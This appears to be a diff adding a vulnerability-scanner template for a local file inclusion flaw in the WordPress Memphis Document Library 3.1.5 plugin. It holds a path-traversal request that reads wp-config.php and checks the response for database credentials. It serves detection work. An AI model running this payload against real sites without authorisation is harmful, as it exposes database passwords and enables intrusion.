@@ -1,0 +1,30 @@
+id: wp-memphis-documents-library-lfi
+info:
+  name: WordPress Memphis Document Library 3.1.5 - Local File Inclusion
+  severity: high
+  tags:
+  - wpscan
+  - wordpress
+  - wp-plugin
+  - lfi
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/mdocs-posts/?mdocs-img-preview=../../../wp-config.php'
+  - '{{BaseURL}}/?mdocs-img-preview=../../../wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
